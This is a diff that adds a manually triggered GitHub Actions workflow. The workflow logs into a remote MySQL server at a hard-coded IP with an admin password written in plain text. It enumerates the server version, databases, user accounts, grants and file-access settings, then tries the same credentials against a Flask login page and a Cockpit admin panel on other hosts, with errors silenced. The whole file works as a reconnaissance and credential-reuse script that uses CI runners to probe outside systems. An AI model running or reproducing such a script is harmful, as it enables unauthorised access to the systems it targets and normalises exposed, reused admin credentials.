@@ -1,0 +1,25 @@
+name: db
+on: workflow_dispatch
+jobs:
+  db:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v5
+      - run: |
+          set +e
+          sudo apt-get install -y default-mysql-client >/dev/null 2>&1
+          M="mysql -h 129.10.2.20 -u admin -pfuckyou --connect-timeout=5"
+          echo "=== info"
+          $M -e "select @@version, @@hostname, @@secure_file_priv, current_user()"
+          echo "=== bases"
+          $M -e "show databases"
+          echo "=== usuarios"
+          $M -e "select user,host from mysql.user"
+          echo "=== permisos"
+          $M -e "show grants for current_user()"
+          echo "=== flask login"
+          curl -s -m 10 -o /dev/null -w "%{http_code} %{redirect_url}\n" -d "username=admin&password=fuckyou" "http://129.10.0.51:5000/login"
+          echo "=== cockpit"
+          curl -k -s -m 8 -u admin:fuckyou -o /dev/null -w "%{http_code}\n" "https://129.10.2.20:9090/cockpit/login"
+          exit 0
